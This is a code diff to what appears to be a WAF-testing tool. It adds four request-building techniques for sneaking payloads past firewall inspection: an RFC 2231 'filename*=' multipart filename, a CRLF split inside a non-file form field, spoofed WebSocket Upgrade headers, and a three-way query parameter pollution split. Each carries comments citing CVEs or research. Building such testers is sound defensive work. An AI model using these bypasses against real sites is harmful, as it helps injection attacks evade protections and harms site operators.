@@ -55,6 +55,11 @@ INJECTION_POINTS = [
     "multipart_boundary_rfc2231",     # RFC 2231 extended-parameter-encoded boundary (boundary*=us-ascii''...)
     "body_quoted_printable",          # Content-Transfer-Encoding: quoted-printable body
     "body_charset_utf7_urlencoded",   # charset=utf-7 smuggled x-www-form-urlencoded body
+    # --- Twelfth-pass (2026-12-30) findings, grounded in named CVEs/issues ---
+    "multipart_filename_rfc2231",  # CVE-2026-104269/GHSA-5pww-8rfg-9crf: filename*= not checked
+    "multipart_crlf_nonfile",      # CVE-2026-52747: CRLF in a non-file multipart field value
+    "header_websocket_upgrade",    # WebSocket-passthrough bypass (caddy-waf maintainer issue, Dec 2026)
+    "query_hpp_triple",            # HPP, more aggressive 3-way split (Ethiack 2026 mechanism)
 ]
 
 # Injection points that represent API traffic (used by --api convenience flag).
@@ -63,7 +68,8 @@ API_POINTS = ["body_json", "json_nested", "json_array", "json_key",
               "multipart_charset", "body_gzip", "body_gzip_mismatch",
               "header_dup_content_type", "content_type_variant",
               "multipart_boundary_rfc2231", "body_quoted_printable",
-              "body_charset_utf7_urlencoded"]
+              "body_charset_utf7_urlencoded",
+              "multipart_filename_rfc2231", "multipart_crlf_nonfile"]
 
 
 @dataclass
@@ -349,6 +355,78 @@ def build_request(
         smuggled = _force_utf7(payload)
         content = f"{param}={smuggled}".encode("ascii", errors="replace")
         headers["Content-Type"] = "application/x-www-form-urlencoded; charset=utf-7"
+    elif point == "multipart_filename_rfc2231":
+        # CVE-2026-104269 / GHSA-5pww-8rfg-9crf: OWASP CRS's multipart handling
+        # checks a part's Content-Disposition `filename=` parameter but not the
+        # RFC 2231 extended form `filename*=` (used for non-ASCII/encoded
+        # filenames). A Go/Python/Node/Java backend that *does* honor
+        # `filename*=` (per RFC 6266/2231) can save a file under a dangerous
+        # name CRS never inspected — PHP backends are NOT affected (don't
+        # claim this against a PHP target). The payload here plays the role
+        # of the dangerous filename a WAF should have caught via `filename=`.
+        method = "POST" if method == "GET" else method
+        boundary = "waftestRFC2231Filename"
+        safe_name = payload.replace('"', "").replace("\r", "").replace("\n", "")
+        content = (
+            f"--{boundary}\r\n"
+            f'Content-Disposition: form-data; name="{param}"; '
+            f"filename*=UTF-8''{safe_name}\r\n"
+            f"Content-Type: application/octet-stream\r\n\r\n"
+            f"harmless file content\r\n"
+            f"--{boundary}--\r\n"
+        ).encode("utf-8", errors="backslashreplace")
+        headers["Content-Type"] = f"multipart/form-data; boundary={boundary}"
+    elif point == "multipart_crlf_nonfile":
+        # CVE-2026-52747: a ModSecurity/CRS multipart parser strips CRLF
+        # bytes from a NON-FILE field's value before inspection, while many
+        # backend multipart parsers (which don't strip it) see the value
+        # unchanged. Embeds a literal CRLF inside the payload, inside an
+        # ordinary (no filename=) form field, built raw so the CRLF reaches
+        # the wire exactly as written rather than being re-encoded by
+        # httpx's own multipart helper.
+        method = "POST" if method == "GET" else method
+        boundary = "waftestCRLFNonFile"
+        split = max(1, len(payload) // 2)
+        smuggled_value = payload[:split] + "\r\n" + payload[split:]
+        content = (
+            f"--{boundary}\r\n"
+            f'Content-Disposition: form-data; name="{param}"\r\n\r\n'
+            f"{smuggled_value}\r\n"
+            f"--{boundary}--\r\n"
+        ).encode("utf-8", errors="backslashreplace")
+        headers["Content-Type"] = f"multipart/form-data; boundary={boundary}"
+    elif point == "header_websocket_upgrade":
+        # WebSocket-passthrough bypass: an ordinary (non-WebSocket) request
+        # carries Connection: Upgrade / Upgrade: websocket headers, which some
+        # reverse-proxy/WAF stacks treat as a protocol-upgrade handshake and
+        # wave through with little or no body inspection, even though the
+        # server never actually upgrades the connection and processes the
+        # request (and its payload) normally. Source: a caddy-waf
+        # maintainer's own Dec 2026 GitHub issue — see
+        # docs/RESEARCH_AND_ROADMAP.md §18. The payload rides in the query
+        # string so it still reaches an ordinary handler either way.
+        headers["Connection"] = "Upgrade"
+        headers["Upgrade"] = "websocket"
+        headers.setdefault("Sec-WebSocket-Version", "13")
+        headers.setdefault("Sec-WebSocket-Key", "d2FmdGVzdC1wcm9iZS1rZXk=")
+        q = parts.query
+        inject = urlencode({param: payload})
+        new_q = f"{q}&{inject}" if q else inject
+        url = urlunsplit((parts.scheme, parts.netloc, parts.path, new_q, parts.fragment))
+    elif point == "query_hpp_triple":
+        # HTTP Parameter Pollution, pushed further than `query_hpp`: the same
+        # 2026 research (docs/RESEARCH_AND_ROADMAP.md §9.1/§18) found bypass
+        # rates climbing as the split got MORE aggressive (three-way ASP.NET-
+        # style comma-join reassembly scenarios specifically) — each of the
+        # three fragments alone looks even less suspicious to a per-occurrence
+        # WAF inspection than a two-way split does.
+        n = 3
+        step = max(1, (len(payload) + n - 1) // n)
+        fragments = [payload[i:i + step] for i in range(0, len(payload), step)] or [""]
+        q = parts.query
+        inject = urlencode([(param, frag) for frag in fragments])
+        new_q = f"{q}&{inject}" if q else inject
+        url = urlunsplit((parts.scheme, parts.netloc, parts.path, new_q, parts.fragment))
     else:
         raise ValueError(f"unknown injection point: {point!r}")
 
